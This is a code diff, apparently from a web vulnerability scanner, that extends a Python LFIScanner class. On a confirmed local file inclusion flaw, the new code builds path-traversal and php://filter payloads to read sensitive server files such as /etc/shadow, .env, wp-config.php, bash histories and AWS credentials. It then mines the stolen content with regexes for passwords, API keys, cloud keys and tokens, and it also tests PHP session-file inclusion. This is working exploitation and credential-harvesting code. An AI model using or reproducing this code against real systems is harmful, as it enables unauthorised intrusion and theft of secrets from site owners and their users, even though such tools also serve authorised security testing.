@@ -377,6 +377,30 @@ class LFIScanner:
                     results.extend(result)
                     logger.info(f"[LFI] VULNERABLE: {pname} on {url[:50]}")
 
+                    # v7.4: Auto-read high-value files on confirmed LFI
+                    for r in result:
+                        if r.vulnerable and r.lfi_type in ("traversal", "php_filter"):
+                            try:
+                                extracted = await self._auto_read_files(
+                                    url, pname, params, session, baseline_len, r,
+                                )
+                                if extracted:
+                                    r.file_read += f" (+{len(extracted)} files)"
+                            except Exception as _ar_err:
+                                logger.debug(f"[LFI] Auto-read error: {_ar_err}")
+                            break  # Only auto-read once per param
+
+                    # v7.4: PHP session file inclusion test
+                    if not any(r.lfi_type == "session_include" for r in result):
+                        try:
+                            sess_result = await self._test_session_inclusion(
+                                url, pname, params, session, baseline_len,
+                            )
+                            if sess_result:
+                                results.append(sess_result)
+                        except Exception as _se:
+                            logger.debug(f"[LFI] Session inclusion test error: {_se}")
+
         if results:
             logger.info(f"[LFI] Found {len(results)} LFI/traversal issues on {url[:60]}")
 
@@ -822,6 +846,196 @@ class LFIScanner:
             except Exception as _exc:
                 logger.debug(f"Suppressed Exception: {_exc}")
                 continue
+
+        return None
+
+    # ──────────────────────────────────────────────────────────
+    # v7.4: Auto-download high-value files on confirmed LFI
+    # ──────────────────────────────────────────────────────────
+
+    # Files to auto-read when LFI is confirmed (prioritized by value)
+    _AUTO_READ_FILES_LINUX = [
+        "/etc/passwd", "/etc/shadow", "/etc/hosts",
+        "/proc/self/environ", "/proc/version", "/proc/self/cmdline",
+        "/etc/os-release",
+        "/.env", "/var/www/.env", "/var/www/html/.env",
+        "/var/www/html/wp-config.php", "/var/www/html/config.php",
+        "/var/www/html/configuration.php",
+        "/var/www/html/.htaccess",
+        "/home/www-data/.bash_history",
+        "/root/.bash_history",
+        "/etc/mysql/my.cnf", "/etc/postgresql/pg_hba.conf",
+    ]
+    _AUTO_READ_FILES_WINDOWS = [
+        "C:\\Windows\\win.ini", "C:\\Windows\\System32\\drivers\\etc\\hosts",
+        "C:\\inetpub\\wwwroot\\web.config",
+        "C:\\inetpub\\wwwroot\\.env",
+        "C:\\Users\\Administrator\\.aws\\credentials",
+    ]
+
+    # Secret patterns for content analysis
+    _SECRET_PATTERNS = [
+        (re.compile(r'(?:password|passwd|pwd)\s*[:=]\s*["\']?([^\s"\']{3,})', re.I), "password"),
+        (re.compile(r'(?:api[_-]?key|apikey)\s*[:=]\s*["\']?([A-Za-z0-9_\-]{16,})', re.I), "api_key"),
+        (re.compile(r'(?:secret[_-]?key|app[_-]?secret)\s*[:=]\s*["\']?([^\s"\']{8,})', re.I), "secret_key"),
+        (re.compile(r'(?:DB_PASSWORD|DATABASE_PASSWORD|MYSQL_PASSWORD)\s*=\s*["\']?([^\s"\']+)', re.I), "db_password"),
+        (re.compile(r'(?:DB_HOST|DATABASE_HOST)\s*=\s*["\']?([^\s"\']+)', re.I), "db_host"),
+        (re.compile(r'(?:DB_USER|DATABASE_USER|MYSQL_USER)\s*=\s*["\']?([^\s"\']+)', re.I), "db_user"),
+        (re.compile(r'(?:sk_live|sk_test|pk_live|pk_test)_[A-Za-z0-9]{20,}', re.I), "stripe_key"),
+        (re.compile(r'AKIA[0-9A-Z]{16}', re.I), "aws_access_key"),
+        (re.compile(r'(?:mongodb|mysql|postgres|redis)://[^\s"\']+', re.I), "connection_string"),
+        (re.compile(r'(?:private[_-]?key|BEGIN RSA PRIVATE KEY)', re.I), "private_key"),
+        (re.compile(r'(?:access[_-]?token|auth[_-]?token)\s*[:=]\s*["\']?([^\s"\']{16,})', re.I), "access_token"),
+    ]
+
+    async def _auto_read_files(
+        self, url: str, param: str, params: Dict,
+        session: aiohttp.ClientSession, baseline_len: int,
+        lfi_result: LFIResult,
+    ) -> Dict[str, str]:
+        """On confirmed LFI, auto-read high-value files and extract secrets.
+
+        Returns:
+            Dict mapping file path → extracted content
+        """
+        extracted = {}
+        os_type = lfi_result.os_detected or "linux"
+        working_payload = lfi_result.payload_used
+
+        # Determine the traversal prefix that worked
+        prefix = ""
+        if "../" in working_payload:
+            # Extract the traversal portion
+            parts = working_payload.split("etc/")
+            if len(parts) > 1:
+                prefix = parts[0]
+            else:
+                parts = working_payload.split("Windows/")
+                if len(parts) > 1:
+                    prefix = parts[0]
+                else:
+                    prefix = "../" * 8
+        elif working_payload.startswith("php://filter"):
+            prefix = "php://filter/convert.base64-encode/resource="
+        else:
+            prefix = "../" * 8
+
+        file_list = self._AUTO_READ_FILES_LINUX if os_type == "linux" else self._AUTO_READ_FILES_WINDOWS
+
+        for target_file in file_list:
+            try:
+                # Build traversal payload
+                if prefix.startswith("php://filter"):
+                    payload = f"{prefix}{target_file}"
+                else:
+                    clean_file = target_file.lstrip("/").lstrip("C:\\")
+                    payload = f"{prefix}{clean_file}"
+
+                test_url = self._inject_param(url, param, params, payload)
+                async with session.get(
+                    test_url, ssl=False,
+                    timeout=aiohttp.ClientTimeout(total=self.timeout),
+                    allow_redirects=False,
+                ) as resp:
+                    if resp.status >= 400:
+                        continue
+                    raw = await resp.content.read(200_000)
+                    body = raw.decode('utf-8', errors='replace')
+
+                # Check if we actually got file content
+                if abs(len(body) - baseline_len) < 100:
+                    continue  # Likely same as baseline — file not found
+
+                # For php://filter, decode base64
+                if prefix.startswith("php://filter"):
+                    b64_match = re.search(r'([A-Za-z0-9+/]{30,}={0,2})', body)
+                    if b64_match:
+                        try:
+                            body = base64.b64decode(b64_match.group(1)).decode('utf-8', errors='replace')
+                        except Exception:
+                            continue
+
+                # Validate content (not just an error page)
+                if len(body) > 50 and body != lfi_result.evidence:
+                    # Quick sanity: check for file-like content
+                    file_like = any([
+                        re.search(r'root:.*:0:0:', body),
+                        re.search(r'\[fonts\]', body, re.I),
+                        re.search(r'PATH=|HOME=|DB_|APP_|SECRET_', body),
+                        re.search(r'<?php|<?xml|#!/', body),
+                        re.search(r'127\.0\.0\.1.*localhost', body),
+                        re.search(r'RewriteEngine|AuthType', body, re.I),
+                        re.search(r'password|secret|key|token|credential', body, re.I),
+                        len(body.strip().split('\n')) > 2,
+                    ])
+                    if file_like:
+                        extracted[target_file] = body[:5000]
+                        logger.info(f"[LFI] Auto-read: {target_file} ({len(body)} bytes)")
+
+            except Exception as e:
+                logger.debug(f"[LFI] Auto-read error for {target_file}: {e}")
+                continue
+
+            await asyncio.sleep(0.05)
+
+        # Extract secrets from all read files
+        if extracted:
+            all_secrets = []
+            for fpath, content in extracted.items():
+                for pattern, secret_type in self._SECRET_PATTERNS:
+                    for m in pattern.finditer(content):
+                        secret_str = f"{secret_type}({fpath}): {m.group()[:80]}"
+                        all_secrets.append(secret_str)
+            if all_secrets:
+                lfi_result.evidence += f" | Secrets: {'; '.join(all_secrets[:10])}"
+                logger.info(f"[LFI] Extracted {len(all_secrets)} secrets from {len(extracted)} files")
+
+        return extracted
+
+    # ──────────────────────────────────────────────────────────
+    # v7.4: PHP session file inclusion
+    # ──────────────────────────────────────────────────────────
+
+    async def _test_session_inclusion(
+        self, url: str, param: str, params: Dict,
+        session: aiohttp.ClientSession, baseline_len: int,
+    ) -> Optional[LFIResult]:
+        """Test PHP session file inclusion (/tmp/sess_<PHPSESSID>)."""
+        # First, get a session ID from cookies
+        try:
+            async with session.get(url, ssl=False,
+                                  timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                cookies = resp.cookies
+                phpsessid = None
+                for name, cookie in cookies.items():
+                    if name.upper() == 'PHPSESSID':
+                        phpsessid = cookie.value
+                        break
+                if not phpsessid:
+                    return None
+        except Exception:
+            return None
+
+        # Try to include the session file
+        session_paths = [
+            f"/tmp/sess_{phpsessid}",
+            f"/var/lib/php/sessions/sess_{phpsessid}",
+            f"/var/lib/php5/sessions/sess_{phpsessid}",
+            f"/var/lib/php/sess_{phpsessid}",
+        ]
+
+        for sess_path in session_paths:
+            payload = "../" * 8 + sess_path.lstrip('/')
+            result = await self._test_payload(
+                url, param, params, payload, "/etc/hosts",
+                "session_include", session, baseline_len,
+            )
+            if result:
+                result.lfi_type = "session_include"
+                result.evidence = f"PHP session file readable: {sess_path}"
+                result.file_read = sess_path
+                result.severity = "critical"
+                return result
 
         return None
 
